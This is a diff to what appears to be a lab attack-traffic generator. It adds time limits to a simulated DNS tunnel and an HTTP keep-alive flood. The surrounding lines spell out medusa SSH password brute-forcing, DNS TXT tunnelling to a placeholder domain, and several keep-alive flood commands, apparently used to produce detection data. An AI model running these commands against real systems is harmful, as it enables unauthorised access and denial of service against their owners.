@@ -595,7 +595,9 @@ TUNNEL_SLOW = """
 import base64, os, random, socket, struct, sys, time
 ip, dst, n = sys.argv[1:]
 s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(0.8); s.bind((ip, 0))
-for i in range(int(n)):                  # one source port, about one query a second
+end = time.time() + 35
+for i in range(int(n)):                  # one source port, about one query a second, for at most 35 s
+    if time.time() > end: break
     data = base64.b32encode(os.urandom(random.randint(16, 28))).decode().rstrip('=').lower()
     labels = [data[j:j + 30] for j in range(0, len(data), 30)] + ['up', 'tunnel', 'example']
     q = os.urandom(2) + b'\\x01\\x00\\x00\\x01' + b'\\0' * 6
@@ -669,7 +671,8 @@ def attack(name, ip, rng):
         "medusa_ssh": ["medusa", "-h", dst, "-u", "labuser", "-P", words, "-M", "ssh", "-t", str(n(2, 5)), "-f"],
         "dns_tunnel_txt": ["python", "-c", TUNNEL_TXT, ip, SERVERS6[0] if v6 else SERVERS4[0], str(n(80, 180))],
         # round 5
-        "ab_keepalive_flood": ["ab", "-q", "-k", "-B", ip, "-n", str(n(1500, 5000)), "-c", str(n(2, 8)), "-s", "5",
+        "ab_keepalive_flood": ["ab", "-q", "-k", "-B", ip, "-t", "30", "-n", str(n(1500, 5000)),
+                               "-c", str(n(2, 8)), "-s", "5",
                                f"http://[{dst}]/s" if v6 else f"http://{dst}/s"],
         "py_tls_keepalive_flood": ["python", "-c", TLS_KEEPALIVE, ip, dst, str(n(2, 6)), str(n(100, 400))],
         "curl_keepalive_flood": ["sh", "-c", "timeout 25 curl -s --interface %s -m 25 --parallel --parallel-max %d '%s/s?f=[1-%d]' "
